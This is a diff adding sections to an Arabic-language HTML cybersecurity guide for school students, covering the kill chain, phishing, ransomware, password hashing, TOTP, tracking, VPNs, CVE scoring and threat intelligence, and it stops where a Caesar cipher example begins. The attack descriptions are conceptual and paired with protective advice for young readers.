@@ -114,6 +114,21 @@
     <span class="nav-text">الاستجابة للحوادث</span>
     <span class="check-mark">✓</span>
   </a>
+  <a class="nav-item" data-section="topic15">
+    <span class="nav-icon" style="background:#6c5ce720;color:#6c5ce7">🔒</span>
+    <span class="nav-text">التشفير (Encryption)</span>
+    <span class="check-mark">✓</span>
+  </a>
+  <a class="nav-item" data-section="topic16">
+    <span class="nav-icon" style="background:#e1705520;color:#e17055">🌐</span>
+    <span class="nav-text">OWASP العشرة الأوائل</span>
+    <span class="check-mark">✓</span>
+  </a>
+  <a class="nav-item" data-section="topic17">
+    <span class="nav-icon" style="background:#74b9ff20;color:#0984e3">🔍</span>
+    <span class="nav-text">الطب الشرعي الرقمي</span>
+    <span class="check-mark">✓</span>
+  </a>
   <div class="sidebar-divider"></div>
   <a class="nav-item" data-section="conclusion">
     <span class="nav-icon" style="background:#00b89420;color:#00b894">🏆</span>
@@ -132,7 +147,7 @@
       <h1><span class="emoji">🛡️</span> الأمن السيبراني للطلاب</h1>
       <p>دليل شامل ومبسّط لفهم العالم الرقمي بأمان. تعلم كيف تحمي نفسك وأجهزتك وحساباتك من المخاطر الإلكترونية بأسلوب سهل ومشوّق يناسب طلاب المدارس.</p>
       <div class="hero-stats">
-        <div class="stat-card"><div class="stat-number">+14</div><div class="stat-label">موضوع تعليمي</div></div>
+        <div class="stat-card"><div class="stat-number">+17</div><div class="stat-label">موضوع تعليمي</div></div>
         <div class="stat-card"><div class="stat-number">+50</div><div class="stat-label">مفهوم أساسي</div></div>
         <div class="stat-card"><div class="stat-number">+30</div><div class="stat-label">قصة وتشبيه</div></div>
         <div class="stat-card"><div class="stat-number">+40</div><div class="stat-label">مصطلح تقني</div></div>
@@ -222,6 +237,21 @@
           <h4>الاستجابة للحوادث</h4>
           <p>ماذا تفعل عند الاختراق</p>
         </div>
+        <div class="welcome-card" data-goto="topic15">
+          <div class="card-icon" style="background:#6c5ce715;color:#6c5ce7">🔒</div>
+          <h4>التشفير</h4>
+          <p>كيف تُحمى بياناتك بالرياضيات</p>
+        </div>
+        <div class="welcome-card" data-goto="topic16">
+          <div class="card-icon" style="background:#e1705515;color:#e17055">🌐</div>
+          <h4>OWASP العشرة الأوائل</h4>
+          <p>أخطر ثغرات الويب</p>
+        </div>
+        <div class="welcome-card" data-goto="topic17">
+          <div class="card-icon" style="background:#74b9ff15;color:#0984e3">🔍</div>
+          <h4>الطب الشرعي الرقمي</h4>
+          <p>كيف يتحقق المحققون من الجرائم الإلكترونية</p>
+        </div>
       </div>
     </div>
 
@@ -299,6 +329,33 @@
         </ul>
       </div>
 
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#e1705520;color:#e17055">⚙️</span> كيف يُخطط الهاكر لهجومه؟ — Cyber Kill Chain</h3>
+        <p>معظم الهجمات لا تحصل فجأة — هي عملية مُخطط لها بمراحل. يسميها علماء الأمن <strong>سلسلة القتل السيبراني (Cyber Kill Chain)</strong>:</p>
+        <div class="flow-diagram">
+          <span class="flow-step">1 استطلاع</span><span class="flow-arrow">←</span>
+          <span class="flow-step">2 تسليح</span><span class="flow-arrow">←</span>
+          <span class="flow-step">3 تسليم</span><span class="flow-arrow">←</span>
+          <span class="flow-step">4 اختراق</span><span class="flow-arrow">←</span>
+          <span class="flow-step">5 تثبيت</span><span class="flow-arrow">←</span>
+          <span class="flow-step">6 سيطرة C2</span><span class="flow-arrow">←</span>
+          <span class="flow-step">7 تنفيذ الهدف</span>
+        </div>
+        <ol>
+          <li><strong>الاستطلاع (Reconnaissance):</strong> الهاكر يجمع معلومات عن الهدف — من وسائل التواصل الاجتماعي، جوجل، مواقع الشركات — ويبحث عن ثغرات وأسماء موظفين وإيميلات.</li>
+          <li><strong>التسليح (Weaponization):</strong> يُعدّ سلاحه — ملف PDF أو Word يحتوي كود ضار، أو صفحة تصيد مزيفة.</li>
+          <li><strong>التسليم (Delivery):</strong> يرسل السلاح — عبر إيميل تصيد، رابط مشبوه، أو USB ملوثة.</li>
+          <li><strong>الاختراق (Exploitation):</strong> الضحية تضغط على الرابط أو تفتح الملف فيُشغَّل الكود الضار.</li>
+          <li><strong>التثبيت (Installation):</strong> البرنامج الضار يُثبّت نفسه ويضمن بقاءه حتى بعد إعادة التشغيل.</li>
+          <li><strong>السيطرة والتحكم (C2 — Command &amp; Control):</strong> الجهاز المصاب يتصل بسيرفر الهاكر ليتلقى أوامره.</li>
+          <li><strong>تنفيذ الهدف (Actions on Objectives):</strong> سرقة بيانات، تشفير ملفات، تجسس.</li>
+        </ol>
+        <div class="info-box tip">
+          <span class="box-icon">💡</span>
+          <p>معرفة هذه المراحل تساعد خبراء الأمن على <strong>قطع السلسلة</strong> في أي نقطة — التوقف في مرحلة التسليم أفضل من الانتظار لمرحلة التنفيذ!</p>
+        </div>
+      </div>
+
       <div class="content-block keypoints-block">
         <div class="kp-label">📌 نقاط رئيسية للحفظ</div>
         <div class="key-point"><span class="kp-num">1</span><p><strong>الأمن السيبراني</strong> هو حماية أجهزتك وبياناتك وحساباتك من التهديدات الرقمية.</p></div>
@@ -365,7 +422,7 @@
         </ul>
         <p><strong>أدوات تحقيق السرية:</strong></p>
         <ul>
-          <li>التشفير (Encryption): تحويل البيانات إلى رموز غير مفهومة.</li>
+          <li><strong>التشفير (Encryption):</strong> تحويل البيانات إلى رموز لا يفهمها إلا من يملك المفتاح — الأداة الأقوى لحماية السرية. (للتعمق في كيفية عمله راجع قسم <em>التشفير</em> في القائمة)</li>
           <li>كلمات المرور القوية.</li>
           <li>صلاحيات الوصول (Access Control): تحديد من يقدر يشوف ماذا.</li>
           <li>الشبكات الافتراضية الخاصة (VPN).</li>
@@ -593,6 +650,21 @@
         </ol>
       </div>
 
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#e1705520;color:#e17055">⚙️</span> ماذا يحصل تقنياً عند الضغط على رابط تصيد؟</h3>
+        <p>عندما تضغط على رابط تصيد، هذا ما يجري في الخلفية:</p>
+        <ol>
+          <li><strong>توجيه خفي (Redirect):</strong> الرابط لا يأخذك مباشرة للموقع المزيف — يمر عبر روابط وسيطة متعددة لإخفاء الوجهة الحقيقية وتفادي برامج الحماية.</li>
+          <li><strong>صفحة مزيفة (Phishing Kit):</strong> الموقع المزيف نسخة مطابقة للموقع الحقيقي. الهاكر يصنعها ببرامج جاهزة تسمى "Phishing Kits" تُباع بـ 20 دولار فقط على الدارك ويب!</li>
+          <li><strong>جمع البيانات (Credential Harvesting):</strong> عندما تكتب كلمة مرورك، تُرسَل فوراً لسيرفر الهاكر. أحياناً الصفحة تُعيد توجيهك للموقع الحقيقي بعدها حتى لا تشك!</li>
+          <li><strong>سرقة الكوكيز (Cookie Theft):</strong> بعض الروابط المتقدمة تسرق ملفات تعريف الارتباط (Cookies) من متصفحك — تتيح للهاكر الدخول لحساباتك بدون كلمة مرور!</li>
+        </ol>
+        <div class="info-box info">
+          <span class="box-icon">💡</span>
+          <p>أداة <strong>VirusTotal.com</strong> تتيح لك فحص أي رابط مشبوه دون الضغط عليه — فقط انسخ الرابط والصقه في الموقع!</p>
+        </div>
+      </div>
+
       <div class="content-block keypoints-block">
         <div class="kp-label">📌 نقاط رئيسية للحفظ</div>
         <div class="key-point"><span class="kp-num">1</span><p><strong>التصيد الاحتيالي</strong> هو محاولة خداعك لسرقة معلوماتك عبر رسائل أو مواقع مزيفة.</p></div>
@@ -737,6 +809,25 @@
         </ol>
       </div>
 
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#e1705520;color:#e17055">⚙️</span> الابتزاز المزدوج (Double Extortion) ولماذا البيتكوين؟</h3>
+        <p>هجمات الفدية الحديثة لم تعد تكتفي بتشفير ملفاتك فقط — ظهر نوع أخطر يسمى <strong>الابتزاز المزدوج</strong>:</p>
+        <ol>
+          <li><strong>قبل التشفير:</strong> الهاكر يسرق نسخة من ملفاتك المهمة أولاً ويرفعها لسيرفره.</li>
+          <li><strong>بعد التشفير:</strong> يطلب الفدية مرتين: مرة لفك التشفير، ومرة أخرى لعدم نشر ملفاتك على الإنترنت!</li>
+        </ol>
+        <p><strong>لماذا يطلبون البيتكوين تحديداً؟</strong></p>
+        <ul>
+          <li>المعاملات صعبة التتبع مقارنة بالبنوك التقليدية — لا يوجد بنك وسيط يوقف التحويل.</li>
+          <li>يستخدم المهاجمون <strong>مخلطات البيتكوين (Mixers)</strong> لإخفاء مسار الأموال بشكل أعمق.</li>
+          <li>بعض هجمات الفدية المتقدمة تطلب <strong>Monero</strong> بدلاً من Bitcoin لأنه أكثر سرية.</li>
+        </ul>
+        <div class="info-box tip">
+          <span class="box-icon">💡</span>
+          <p>حتى لو عندك نسخة احتياطية وما ستدفع الفدية، ملفاتك الخاصة ممكن تنتشر! لهذا <strong>تشفير ملفاتك الحساسة</strong> قبل رفعها للسحابة إضافة مهمة.</p>
+        </div>
+      </div>
+
       <div class="content-block keypoints-block">
         <div class="kp-label">📌 نقاط رئيسية للحفظ</div>
         <div class="key-point"><span class="kp-num">1</span><p><strong>برامج الفدية</strong> تشفّر ملفاتك وتطلب فلوس لفك التشفير.</p></div>
@@ -871,6 +962,21 @@
         <p>لو أجبت "لا" على أي سؤال — وقت تغيّر كلمة مرورك!</p>
       </div>
 
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#6c5ce720;color:#6c5ce7">⚙️</span> كيف تُخزَّن كلمات المرور في المواقع؟</h3>
+        <p>المواقع المحترمة لا تحفظ كلمة مرورك كنص عادي — إليك الفرق:</p>
+        <table class="content-table">
+          <thead><tr><th>الطريقة</th><th>كيف تُخزَّن</th><th>مستوى الأمان</th></tr></thead>
+          <tbody>
+            <tr><td><strong>نص عادي (Plain Text)</strong></td><td><code>mypassword123</code></td><td style="color:#e17055;font-weight:700">خطير — لا تثق بهذا الموقع!</td></tr>
+            <tr><td><strong>التجزئة (Hashing)</strong></td><td><code>5f4dcc3b5aa765d61d8327deb882cf99</code></td><td style="color:#d35400;font-weight:700">أفضل</td></tr>
+            <tr><td><strong>التجزئة المملّحة (Salted Hash)</strong></td><td>ملح عشوائي + تجزئة = نتيجة فريدة لكل مستخدم</td><td style="color:#00b894;font-weight:700">الأفضل</td></tr>
+          </tbody>
+        </table>
+        <p><strong>ما هو الـ Hashing؟</strong> دالة رياضية تحوّل أي نص لرمز ثابت الطول. الخاصية الذهبية: لا يمكن العكس — من الرمز لا تستطيع الحصول على كلمة المرور الأصلية. لو الهاكر سرق قاعدة البيانات، يرى رموزاً مشفرة لا كلمات مرور حقيقية.</p>
+        <p><strong>هل كلمة مرورك انكشفت في اختراق سابق؟</strong> موقع <strong>haveibeenpwned.com</strong> يتيح لك إدخال إيميلك لتعرف إن كان في قواعد بيانات مسرّبة — بدون الحاجة لكلمة مرورك!</p>
+      </div>
+
       <div class="content-block keypoints-block">
         <div class="kp-label">📌 نقاط رئيسية للحفظ</div>
         <div class="key-point"><span class="kp-num">1</span><p><strong>كلمة المرور القوية</strong> طويلة (12+ حرف) ومعقدة (أحرف + أرقام + رموز).</p></div>
@@ -981,6 +1087,21 @@
         <div class="info-box warning">
           <span class="box-icon">⚠️</span>
           <p><strong>مهم جداً:</strong> احفظ رموز الاسترداد في مكان آمن. اكتبها على ورقة واحفظها في مكان سري. لا تحفظها على نفس الجهاز اللي عليه تطبيق المصادقة!</p>
+        </div>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#00b89420;color:#00b894">⚙️</span> كيف يعمل تطبيق المصادقة تقنياً؟ — TOTP</h3>
+        <p>تطبيقات مثل Google Authenticator تستخدم بروتوكول يسمى <strong>TOTP (Time-based One-Time Password)</strong>. إليك كيف يعمل:</p>
+        <ol>
+          <li><strong>مشاركة "بذرة سرية" (Secret Seed):</strong> عند تفعيل 2FA، الموقع يشاركك "بذرة" سرية (عادةً كرمز QR تمسحه بالكاميرا). هذه البذرة تُحفظ في تطبيق المصادقة فقط.</li>
+          <li><strong>حساب الرمز:</strong> التطبيق يدمج البذرة + الوقت الحالي (بدقة 30 ثانية) في معادلة رياضية خاصة (HMAC-SHA1) → ينتج رمز من 6 أرقام.</li>
+          <li><strong>التحقق:</strong> الموقع يطبّق نفس المعادلة بنفس البذرة والوقت → يحصل على نفس الرمز → يتحقق من تطابقهما.</li>
+        </ol>
+        <p><strong>لماذا يتغير الرمز كل 30 ثانية؟</strong> لو اعترض أحد الرمز، لن يكون مفيداً بعد 30 ثانية — ينتهي صلاحيته تلقائياً!</p>
+        <div class="info-box info">
+          <span class="box-icon">💡</span>
+          <p><strong>مستقبل المصادقة — PassKeys:</strong> تقنية جديدة تستبدل كلمة المرور + 2FA بمفتاح رقمي مرتبط بجهازك وببصمتك. أبل وجوجل ومايكروسوفت بدأت تعتمدها — المستقبل بدون كلمات مرور!</p>
         </div>
       </div>
 
@@ -1109,6 +1230,21 @@
         </div>
       </div>
 
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#6c5ce720;color:#6c5ce7">⚙️</span> الكوكيز وتتبع المتصفح — كيف تتعقبك المواقع؟</h3>
+        <p><strong>ما هي الكوكيز (Cookies)؟</strong> ملفات صغيرة تحفظها المواقع على جهازك لتتذكر معلومات عنك.</p>
+        <ul>
+          <li><strong>كوكيز ضرورية:</strong> تُبقيك مسجلاً في المواقع — بدونها ستعيد تسجيل الدخول في كل صفحة.</li>
+          <li><strong>كوكيز التتبع (Tracking Cookies):</strong> تتبع تنقّلك بين المواقع المختلفة. لهذا تبحث عن حذاء في موقع ثم ترى إعلانات أحذية في مواقع أخرى!</li>
+          <li><strong>كوكيز الطرف الثالث (Third-Party Cookies):</strong> تضعها شركات إعلانية (مثل Google Ads) في مواقع ثانية لبناء ملف تفصيلي عن اهتماماتك وبيعه للمعلنين.</li>
+        </ul>
+        <p><strong>بصمة المتصفح (Browser Fingerprinting):</strong> طريقة تتبع أذكى من الكوكيز — المواقع تجمع معلومات عن متصفحك (الإصدار، الإضافات، دقة الشاشة، خطوط النظام) لإنشاء "بصمة" فريدة تُميّزك حتى بدون كوكيز وحتى في وضع Incognito!</p>
+        <div class="info-box tip">
+          <span class="box-icon">💡</span>
+          <p>إضافة <strong>uBlock Origin</strong> للمتصفح تحظر متتبعي الطرف الثالث. وتفعيل "<strong>Do Not Track</strong>" في إعدادات المتصفح يطلب من المواقع عدم تتبعك (لكن الالتزام به اختياري من ناحيتها).</p>
+        </div>
+      </div>
+
       <div class="content-block keypoints-block">
         <div class="kp-label">📌 نقاط رئيسية للحفظ</div>
         <div class="key-point"><span class="kp-num">1</span><p><strong>تحقق من HTTPS ورمز القفل</strong> قبل إدخال أي معلومات.</p></div>
@@ -1210,6 +1346,18 @@
           <span class="box-icon">💡</span>
           <p><strong>لو فهد:</strong> ما ضغط على الرابط ✓ — كان مفعّل 2FA ✓ — ما كان مربط بطاقة ائتمان مباشرة ✓ — كان تجنّب كل هذا!</p>
         </div>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#fdcb6e20;color:#d35400">⚙️</span> هجوم حشو الاعتمادات (Credential Stuffing)</h3>
+        <p>هجوم منتشر يستخدمه الهاكرز لسرقة حسابات الألعاب بشكل مكثّف وآلي:</p>
+        <ol>
+          <li>الهاكر يحصل على <strong>قائمة ضخمة</strong> من إيميلات وكلمات مرور مسرّبة من اختراقات مواقع أخرى (يشتريها من الدارك ويب بأرخص الأسعار).</li>
+          <li>يُشغّل <strong>برنامجاً آلياً (Bot)</strong> يجرّب هذه البيانات تلقائياً على مئات المواقع — Steam، Epic Games، PlayStation — في نفس الوقت.</li>
+          <li>إذا استخدمت <strong>نفس الإيميل ونفس كلمة المرور</strong> في أكثر من موقع، الهاكر سيدخل حساباتك كلها!</li>
+        </ol>
+        <p><strong>الإحصاء:</strong> في هجوم على شركة ألعاب ضخمة في 2020، تم تجربة أكثر من <strong>100 مليون</strong> مجموعة بيانات في يوم واحد.</p>
+        <p><strong>الحماية الكاملة:</strong> كلمة مرور <strong>فريدة</strong> لكل موقع + تفعيل <strong>2FA</strong> = تُبطل هذا الهجوم بالكامل حتى لو انكشفت كلمة المرور!</p>
       </div>
 
       <div class="content-block keypoints-block">
@@ -1328,6 +1476,22 @@
         <div class="info-box info">
           <span class="box-icon">💡</span>
           <p><strong>الدرس:</strong> التنمر الإلكتروني مو شيء عادي — وأنت تستحق بيئة آمنة. الإبلاغ مو "وشاية" — الإبلاغ شجاعة.</p>
+        </div>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#74b9ff20;color:#0984e3">⚙️</span> كيف تحفظ الأدلة الرقمية بشكل صحيح؟</h3>
+        <p>الأدلة الرقمية مهمة للإبلاغ الرسمي عن التنمر الإلكتروني. إليك الطريقة الصحيحة:</p>
+        <ol>
+          <li><strong>لقطة الشاشة الكاملة (Full Screenshot):</strong> تأكد من ظهور اسم حساب المتنمر، التاريخ والوقت الكاملين، والمحتوى المسيء كاملاً. لا تقتصّ (Crop) الصورة — احفظها كما هي.</li>
+          <li><strong>حفظ الرابط (URL):</strong> انسخ رابط المنشور أو الحساب المسيء بالكامل.</li>
+          <li><strong>البيانات الوصفية (Metadata):</strong> لقطات الشاشة تحفظ تلقائياً تاريخ ووقت الالتقاط — هذه معلومات قانونية مهمة تُثبت توقيت الحادث.</li>
+          <li><strong>لا تحذف المحادثات:</strong> احفظ الأدلة قبل الحظر — بعد الحظر لا تستطيع الوصول للمحادثة القديمة.</li>
+          <li><strong>النسخ الاحتياطي:</strong> احفظ الأدلة في أكثر من مكان — على الهاتف وأرسلها لبريدك الإلكتروني.</li>
+        </ol>
+        <div class="info-box info">
+          <span class="box-icon">💡</span>
+          <p>معظم منصات التواصل (إنستقرام، تيك توك، تويتر) تحتفظ بسجلات الحسابات لفترة حتى بعد الحذف — يمكن استردادها بأمر قانوني من الجهات المختصة إذا لزم الأمر.</p>
         </div>
       </div>
 
@@ -1458,6 +1622,19 @@
         <div class="story-quote"><strong>"هل أقبل إن جدتي تشوف هذا المنشور؟"</strong><br><br>لو الجواب <strong>نعم</strong> — انشر.<br>لو الجواب <strong>لا</strong> — لا تنشر!</div>
       </div>
 
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#a29bfe20;color:#6c5ce7">⚙️</span> وسطاء البيانات وبكسلات التتبع — أشياء تحصل بدون علمك</h3>
+        <p><strong>وسطاء البيانات (Data Brokers):</strong> شركات تجمع معلوماتك من مصادر متعددة وتبيعها:</p>
+        <ul>
+          <li>بيانات تسجيلك في المواقع والتطبيقات.</li>
+          <li>سجل مشترياتك ونشاطك التسوقي.</li>
+          <li>منشوراتك العامة على وسائل التواصل.</li>
+          <li>بيانات التطبيقات المجانية — كثير منها يبيع بياناتك بدل أن يطلب منك مالاً!</li>
+        </ul>
+        <p><strong>بكسل التتبع (Tracking Pixel):</strong> صورة شفافة بحجم 1×1 بكسل مخفية في الإيميلات. عندما تفتح الإيميل، يُحمَّل البكسل فيُبلَّغ المرسل أنك فتحت الرسالة، ويُسجَّل وقت الفتح وعنوان IP الخاص بك — بدون علمك! كثير من النشرات التسويقية تستخدمها.</p>
+        <p><strong>الحماية:</strong> عطّل تحميل الصور التلقائي في بريدك الإلكتروني، واستخدم إيميلاً منفصلاً للتسجيل في المواقع غير المهمة.</p>
+      </div>
+
       <div class="content-block keypoints-block">
         <div class="kp-label">📌 نقاط رئيسية للحفظ</div>
         <div class="key-point"><span class="kp-num">1</span><p><strong>ما تنشره على الإنترنت يبقى للأبد</strong> — حتى لو حذفته.</p></div>
@@ -1541,6 +1718,23 @@
         <p>في مايو 2017، انتشر هجوم WannaCry حول العالم وأصاب أكثر من 200,000 جهاز. الهجوم استغل ثغرة في Windows اسمها EternalBlue.</p>
         <p><strong>الحقيقة المؤلمة:</strong> مايكروسوفت أطلقت تحديثاً يسد هذه الثغرة <strong>قبل شهرين</strong> من الهجوم! كل الأجهزة اللي تضررت كانت أجهزة <strong>لم يتم تحديثها</strong>.</p>
         <p>الأجهزة المحدّثة كانت محمية بالكامل. <strong>شهران من التأخير في التحديث = 200,000 جهاز مخترق!</strong></p>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#e1705520;color:#e17055">⚙️</span> نظام CVE — كيف تُصنَّف الثغرات الأمنية عالمياً؟</h3>
+        <p>كل ثغرة أمنية تُكتشف في العالم تحصل على رمز موحّد يسمى <strong>CVE (Common Vulnerabilities and Exposures)</strong>:</p>
+        <p><strong>شكل الرمز:</strong> <code>CVE-2017-0144</code> — السنة هي 2017، والرقم 0144 هو رقم الثغرة. هذا كان رمز ثغرة EternalBlue اللي استغلها WannaCry!</p>
+        <p><strong>درجة الخطورة — CVSS (نقاط من 0 إلى 10):</strong></p>
+        <table class="content-table">
+          <thead><tr><th>النقاط</th><th>الخطورة</th><th>ماذا تفعل؟</th></tr></thead>
+          <tbody>
+            <tr><td>9.0 - 10.0</td><td style="color:#e17055;font-weight:700">حرجة (Critical)</td><td>حدّث فوراً — لا تتأخر!</td></tr>
+            <tr><td>7.0 - 8.9</td><td style="color:#d35400;font-weight:700">عالية (High)</td><td>حدّث في أقرب وقت</td></tr>
+            <tr><td>4.0 - 6.9</td><td style="color:#fdcb6e;font-weight:700">متوسطة (Medium)</td><td>حدّث مع الدورة العادية</td></tr>
+            <tr><td>0.1 - 3.9</td><td style="color:#00b894;font-weight:700">منخفضة (Low)</td><td>خطر منخفض</td></tr>
+          </tbody>
+        </table>
+        <p>عندما تسمع "تحديث أمني عاجل"، هذا يعني غالباً اكتشاف ثغرة بنقاط 9+ وتحتاج تحديثاً فورياً قبل أن يستغلها الهاكرز!</p>
       </div>
 
       <div class="content-block keypoints-block">
@@ -1659,6 +1853,22 @@
         <p><strong>ماجد</strong> كان يسوي نسخة احتياطية أسبوعياً: ملفاته المدرسية على Google Drive (تلقائي)، صوره على Google Photos (تلقائي)، نسخة كاملة شهرية على هارد خارجي.</p>
         <p>لما تعطّل كمبيوتر ماجد (نفس الكمبيوتر — نفس الماركة!)، اشترى كمبيوتر جديد ورجّع كل شيء في ساعة واحدة.</p>
         <p><strong>نفس المشكلة — نتيجتان مختلفتان تماماً. الفرق: النسخة الاحتياطية.</strong></p>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#74b9ff20;color:#0984e3">⚙️</span> تشفير النسخة الاحتياطية — طبقة حماية إضافية</h3>
+        <p>النسخة الاحتياطية نفسها تحتاج حماية! لو سُرق هارد دسكك الخارجي، سارق البيانات يصل لكل ملفاتك مباشرة.</p>
+        <p><strong>تشفير النسخ الاحتياطية</strong> يحول محتوى النسخة لرموز غير مقروءة — لا يمكن فتحها إلا بكلمة مرور. حتى لو سُرق الهارد، ملفاتك آمنة!</p>
+        <p><strong>كيف تفعّل التشفير؟</strong></p>
+        <ul>
+          <li><strong>آيفون:</strong> عند عمل نسخة عبر iTunes/Finder، فعّل "<strong>Encrypt local backup</strong>" — يشفّر النسخة بكلمة مرور تختارها.</li>
+          <li><strong>Windows:</strong> استخدم <strong>BitLocker</strong> لتشفير الهارد الخارجي بالكامل (متوفر في Windows 10/11 Pro).</li>
+          <li><strong>لجميع الأنظمة:</strong> برنامج <strong>VeraCrypt</strong> (مجاني ومفتوح المصدر) لإنشاء خزنة مشفرة لملفاتك الأهم.</li>
+        </ul>
+        <div class="info-box tip">
+          <span class="box-icon">💡</span>
+          <p><strong>اختبر نسختك الاحتياطية!</strong> جرّب استعادة ملف واحد منها كل شهر. النسخة الاحتياطية التي لم تختبر استعادتها ليست نسخة احتياطية موثوقة!</p>
+        </div>
       </div>
 
       <div class="content-block keypoints-block">
@@ -1790,6 +2000,31 @@
           <li>حدّث برنامج الراوتر.</li>
         </ol>
         <p>بعد هالتغييرات، الإنترنت رجع سريع والشبكة صارت آمنة.</p>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#6c5ce720;color:#6c5ce7">⚙️</span> كيف يعمل الـ VPN تقنياً؟ — النفق الرقمي المشفر</h3>
+        <p><strong>VPN = Virtual Private Network = شبكة افتراضية خاصة</strong></p>
+        <p><strong>المشكلة بدون VPN:</strong> بياناتك تنتقل مباشرة من جهازك للإنترنت — مزود الإنترنت والمواقع ومن على نفس الشبكة يرون نشاطك.</p>
+        <p><strong>كيف يحل VPN المشكلة — تقنية النفق (Tunneling):</strong></p>
+        <ol>
+          <li>بياناتك تُشفَّر كاملاً على جهازك قبل الإرسال.</li>
+          <li>تُرسَل عبر "نفق" مشفر مباشرة لسيرفر الـ VPN.</li>
+          <li>سيرفر الـ VPN يفك التشفير ويُرسل البيانات للموقع المقصود — <strong>بعنوان IP الـ VPN لا عنوانك الحقيقي</strong>.</li>
+          <li>الردود تعود عبر نفس النفق المشفر لجهازك.</li>
+        </ol>
+        <table class="content-table">
+          <thead><tr><th>ما يحميك منه VPN</th><th>ما لا يحميك منه VPN</th></tr></thead>
+          <tbody>
+            <tr><td>التجسس على شبكات Wi-Fi العامة</td><td>الفيروسات والبرامج الضارة</td></tr>
+            <tr><td>إخفاء عنوان IP الحقيقي</td><td>تتبعك في المواقع التي سجّلت فيها</td></tr>
+            <tr><td>تشفير البيانات بين جهازك والـ VPN</td><td>التصيد الاحتيالي</td></tr>
+          </tbody>
+        </table>
+        <div class="info-box warning">
+          <span class="box-icon">⚠️</span>
+          <p>تجنّب VPN المجانية! كثير منها تجمع بياناتك وتبيعها — وهو عكس الهدف. استخدم خدمات موثوقة مثل <strong>ProtonVPN</strong> أو <strong>Mullvad</strong>.</p>
+        </div>
       </div>
 
       <div class="content-block keypoints-block">
@@ -2004,6 +2239,25 @@
       </div>
 
       <div class="content-block">
+        <h3><span class="block-icon" style="background:#fdcb6e20;color:#d35400">⚙️</span> استخبارات التهديدات (Threat Intelligence)</h3>
+        <p><strong>Threat Intelligence</strong> هو جمع وتحليل معلومات عن التهديدات السيبرانية الحالية والقادمة، واستخدامها في الحماية المسبقة بدلاً من الانتظار حتى يقع الهجوم.</p>
+        <p><strong>مستويات Threat Intelligence:</strong></p>
+        <ul>
+          <li><strong>تكتيكي (Tactical):</strong> معلومات تقنية مباشرة — عناوين IP ضارة، أسماء ملفات برامج ضارة، أنماط الهجوم. يستخدمها المحللون لبرمجة أنظمة الحماية.</li>
+          <li><strong>تشغيلي (Operational):</strong> معلومات عن حملات هجوم بعينها — من هم المهاجمون وماذا يستهدفون وما أساليبهم.</li>
+          <li><strong>استراتيجي (Strategic):</strong> نظرة عامة للتهديدات لصانعي القرار — توجهات الهجمات العالمية وتأثيرها.</li>
+        </ul>
+        <p><strong>مؤشرات الاختراق (Indicators of Compromise — IOCs):</strong> علامات تدل إن نظاماً تم اختراقه:</p>
+        <ul>
+          <li>عناوين IP مشبوهة تتصل بالشبكة في ساعات غير اعتيادية.</li>
+          <li>أسماء ملفات أو مسارات تتطابق مع برامج ضارة معروفة.</li>
+          <li>تغييرات غير مصرّح بها في ملفات النظام الحساسة.</li>
+          <li>حركة شبكة عالية غير طبيعية تتجه لعناوين IP خارجية.</li>
+        </ul>
+        <p>منصات مثل <strong>VirusTotal</strong> و<strong>MISP</strong> تتيح تبادل هذه المعلومات بين المؤسسات — مشاركة معلومات التهديدات تحمي الجميع!</p>
+      </div>
+
+      <div class="content-block">
         <h3><span class="block-icon" style="background:#6c5ce720;color:#6c5ce7">📊</span> مؤشرات الأداء في الاستجابة للحوادث</h3>
         <table class="content-table">
           <thead><tr><th>المؤشر</th><th>الوصف</th><th>الهدف</th></tr></thead>
@@ -2028,6 +2282,519 @@
       <div class="content-block didyouknow-block">
         <div class="dyk-label">💡 هل تعلم؟</div>
         <p>متوسط الوقت لاكتشاف اختراق هو <strong>197 يوماً</strong> — يعني الهاكر ممكن يكون داخل شبكتك لأكثر من <strong>6 أشهر</strong> قبل ما تكتشفه! ومتوسط تكلفة الاختراق الواحد للمؤسسة هو <strong>4.45 مليون دولار</strong>. الشركات اللي عندها خطة استجابة مُجهزة ومُختبرة توفّر في المتوسط <strong>2.66 مليون دولار</strong> مقارنة بالشركات اللي ما عندها خطة!</p>
+      </div>
+    </div>
+
+    <!-- ══════════ TOPIC 15 ══════════ -->
+    <div id="topic15" class="section">
+      <div class="section-header">
+        <h2 class="section-title">🔒 التشفير (Encryption) — الدرع الرياضي لبياناتك</h2>
+      </div>
+
+      <!-- ① مدخل -->
+      <div class="content-block intro-block">
+        <p>فكرة إخفاء المعلومات عن الغرباء قديمة قِدَم البشرية. قبل آلاف السنين كان الجنرالات يرسلون رسائل مشفّرة لقادتهم في ساحة المعركة. اليوم، نفس المبدأ يحمي رسائلك ومعاملاتك البنكية وكلمات مرورك — لكن باستخدام رياضيات بالغة التعقيد بدلاً من قلم وورقة.</p>
+        <p><strong>التشفير</strong> هو علم تحويل المعلومات إلى صيغة لا يفهمها إلا من يملك المفتاح الصحيح. بدونه، كل ما ترسله عبر الإنترنت يسافر كنص مكشوف يقرأه أي شخص على الشبكة.</p>
+      </div>
+
+      <!-- ② الخوارزميات الكلاسيكية — نقطة البداية -->
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#fdcb6e20;color:#e17055">🏛️</span> خوارزميات التشفير الكلاسيكية — من أين بدأت القصة؟</h3>
+        <p>قبل الحاسبات، اخترع البشر طرقاً يدوية لتشفير رسائلهم. هذه الخوارزميات بسيطة بمعايير اليوم، لكنها أساس كل ما جاء بعدها.</p>
+
+        <h4 style="margin:1.2rem 0 0.5rem;color:var(--primary)">🔤 شفرة قيصر (Caesar Cipher)</h4>
+        <p>اخترعها يوليوس قيصر للتواصل مع جنرالاته. الفكرة: ازحّ كل حرف بعدد ثابت في الأبجدية.</p>
+        <div class="terminal-block">
+          <div class="terminal-header"><span>Caesar Cipher — Shift 3</span></div>
+          <div class="terminal-body">
